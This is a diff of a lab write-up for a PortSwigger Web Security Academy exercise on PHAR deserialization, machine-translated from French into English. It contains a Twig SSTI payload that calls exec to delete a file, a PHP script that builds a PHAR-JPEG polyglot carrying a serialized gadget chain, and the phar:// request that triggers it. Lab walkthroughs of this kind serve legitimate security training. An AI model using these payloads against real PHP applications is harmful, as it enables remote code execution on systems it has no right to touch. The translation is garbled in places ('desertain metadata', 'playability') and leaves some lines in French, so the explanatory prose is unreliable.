@@ -1,42 +1,61 @@
 ---
+description: >-
+  PHAR Deserialization with Customized Chain notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: box-open
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# PHAR Deserialization with Customized Chain
 
-# Désérialisation PHAR avec chaîne personnalisée
-
-### Using PHAR deserialization to deploy a custom gadget chain
+### Using PHAR Deserialization to Deploy a Custom Gadget Chain
 
 {% embed url="https://portswigger.net/web-security/deserialization/exploiting/lab-deserialization-using-phar-deserialization-to-deploy-a-custom-gadget-chain" %}
 
-Ce lab ne fait **pas** de désérialisation “classique” de manière explicite. L’idée est de **provoquer** une désérialisation en exploitant le comportement de PHP avec le wrapper **`phar://`**, afin d’atteindre une **RCE** via une **gadget chain personnalisée**, puis supprimer :
+This lab does **no** de-erialization "classic" explicitly. The idea is to **provoke** deserialization by exploiting PHP's behavior with the wrapper **`phar://`**, in order to reach a **RCE** via a **gadget chain custom**, then delete:
 
 * `/home/carlos/morale.txt`
 
-Identifiants fournis :
+Identifier provided:
 
 * `wiener:peter`
 
 <figure><img src="../../.gitbook/assets/image (237).png" alt=""><figcaption></figcaption></figure>
 
-### 1) Repérage côté application
+### (1) Application Side Marking
 
-#### Upload d’avatar
+#### Upload D’avatar
 
-Après authentification, on peut **uploader un fichier** via une requête POST sur la fonctionnalité avatar.1) Repérage côté application
+After authentication, you can **upload a file** via a POST query on the avatar feature.1) Application side marking
 
 <figure><img src="../../.gitbook/assets/image (238).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../.gitbook/assets/image (239).png" alt=""><figcaption></figcaption></figure>
 
-Quand on clique sur l’image de profil, l’application la charge via :
+When you click on the profile image, apply the load via:
 
 * `/cgi-bin/avatar.php?avatar=wiener`
 
 <figure><img src="../../.gitbook/assets/image (240).png" alt=""><figcaption></figcaption></figure>
 
-#### Lecture de fichiers dans `/cgi-bin/`
+#### Play Files in `/cgi-bin/`
 
-En visitant `/cgi-bin/`, on observe une **capacité de lecture** sur plusieurs fichiers (utile pour récupérer le code et construire la chaîne).
+When visiting `/cgi-bin/`, we observe a **playability** on several files (useful to retrieve the code and build the string).
 
 | Name                 | Size  |
 | -------------------- | ----- |
@@ -48,15 +67,15 @@ En visitant `/cgi-bin/`, on observe une **capacité de lecture** sur plusieurs f
 
 <figure><img src="../../.gitbook/assets/image (241).png" alt=""><figcaption></figcaption></figure>
 
-#### 2) Code source récupéré
+#### 2) Source Code Recovered
 
 #### `blog.php`
 
-On y voit une classe `Blog` qui initialise Twig dans `__wakeup()` :
+There is a `Blog` class that initializes Twig in `__wakeup()`:
 
-* `__sleep()` sérialise `user` et `desc`
-* `__wakeup()` construit un `Twig_Environment` avec un template “index” basé sur `desc`
-* `__toString()` rend `index` et injecte `user`
+* `__sleep()` serialise `user` and `desc`
+* `__wakeup()` builds a `Twig_Environment` with a template based on `desc`
+* `__toString()` makes `index` and injects `user`
 
 Point important : `desc` devient directement un **template Twig**, donc on peut viser une **SSTI**.
 
@@ -96,17 +115,17 @@ class Blog {
 
 #### `CustomTemplate.php`
 
-La classe `CustomTemplate` contient :
+The `CustomTemplate` class contains:
 
-* un champ privé `$template_file_path`
-* un destructeur `__destruct()` qui fait :
-  * `@unlink($this->lockFilePath());`
+* a private `$template_file_path` field
+* a `__destruct()` destroyer that makes:
+* `@unlink($this->lockFilePath());`
 
 `lockFilePath()` construit :
 
 * `'templates/' . $this->template_file_path . '.lock'`
 
-Donc si on contrôle `template_file_path` avec un objet qui se convertit en string, on peut influencer le chemin utilisé par `unlink()`.
+So if we control `template_file_path` with an object that converts to string, we can influence the path used by `unlink()`.
 
 ```php
 <?php
@@ -151,31 +170,31 @@ class CustomTemplate {
 ?>
 ```
 
-#### 3) Charge utile Twig (SSTI → exec)
+#### 3) Charge Utile Twig (SSTI → Exec)
 
-Payload Twig utilisé :
+Payload Twig used:
 
 {% embed url="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/PHP.md#twig---basic-injection" %}
 
-Objectif : exécuter `rm /home/carlos/morale.txt`.
+Objective: to execute `rm /home/carlos/morale.txt`.
 
 ```php
 {{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("rm /home/carlos/morale.txt")}}
 ```
 
-### 4) Stratégie d’exploitation : PHAR polyglotte
+### 4) Operating Strategy: Polyglot PHAR
 
-Le défi : l’upload attend une **image**.\
-Solution : créer un fichier **polyglotte** :
+The challenge: the upload awaits a **image**. \
+Solution: Create a **polyglot** file:
 
-* valide comme **JPEG**
-* mais contenant un **PHAR** (format tar/phar) avec **metadata** sérialisée
+* Valid as **JPEG**
+* but containing a **PHAR** (tar/phar format) with **metadata** serialized
 
 {% embed url="https://github.com/kunte0/phar-jpg-polyglot" %}
 
-Pourquoi ça marche :
+Why does it work?
 
-* quand PHP ouvre une ressource via `phar://...`, il peut déclencher la lecture du manifest PHAR et **désérialiser les métadonnées** (donc exécuter `__wakeup`, `__destruct`, etc. selon la chaîne).
+* When PHP opens a resource via `phar://...`, it can trigger reading the PHAR manifest and **desertain metadata** (so run `__wakeup`, `__destruct`, etc. depending on the string).
 
 ```php
 <?php
@@ -190,7 +209,7 @@ function generate_base_phar($o, $prefix){
     $phar->setStub("$prefix<?php __HALT_COMPILER(); ?>");
     $phar->setMetadata($o);
     $phar->stopBuffering();
-    
+
     $basecontent = file_get_contents($tempname);
     @unlink($tempname);
     return $basecontent;
@@ -198,7 +217,7 @@ function generate_base_phar($o, $prefix){
 
 function generate_polyglot($phar, $jpeg){
     $phar = substr($phar, 6); // remove <?php dosent work with prefix
-    $len = strlen($phar) + 2; // fixed 
+    $len = strlen($phar) + 2; // fixed
     $new = substr($jpeg, 0, 2) . "\xff\xfe" . chr(($len >> 8) & 0xff) . chr($len & 0xff) . $phar . substr($jpeg, 2);
     $contents = substr($new, 0, 148) . "        " . substr($new, 156);
 
@@ -252,16 +271,16 @@ file_put_contents($outfile, generate_base_phar($payload, $prefix));
 
 ```
 
-### 5) Chaîne (gadget chain) construite
+### 5) Chaîne (gadget Chain) Construite
 
 Tu fabriques :
 
-* un objet `Blog` avec :
-  * `user = "pwned"`
-  * `desc = <payload Twig SSTI>`
-* puis tu mets cet objet dans `CustomTemplate->template_file_path`
+* a `Blog` object with:
+* `user = "pwned"`
+* `desc = <payload Twig SSTI>`
+* then you put this object in `CustomTemplate->template_file_path`
 
-Comme ça, quand `CustomTemplate` est détruit, `lockFilePath()` va concaténer une valeur provenant d’un objet, ce qui force une conversion en string → appelle `Blog::__toString()` → déclenche `twig->render()` → interprète `desc` → exécute la commande.
+Like that, when `CustomTemplate` is destroyed, `lockFilePath()` will concate a value from an object, which forces a conversion to string → calls `Blog::__toString()` → triggers `twig->render()` → interpret `desc` → executes the command.
 
 ```bash
 php -c php.ini phar_jpg_polyglot.php
@@ -281,10 +300,10 @@ string(216) "O:14:"CustomTemplate":1:{s:18:"template_file_path";O:4:"Blog":2:{s:
 
 <figure><img src="../../.gitbook/assets/image (244).png" alt=""><figcaption></figcaption></figure>
 
-Appel de la ressource via `phar://` :
+Resource call via `phar://`:
 
 * `cgi-bin/avatar.php?avatar=phar://wiener`
 
-À ce moment, l’application ouvre la ressource avec le wrapper PHAR, la metadata est désérialisée, la chaîne se déclenche, et le fichier :
+At that time, the application opens the resource with the PHAR wrapper, the metadata is deserialized, the string triggers, and the file:
 
 * `/home/carlos/morale.txt`
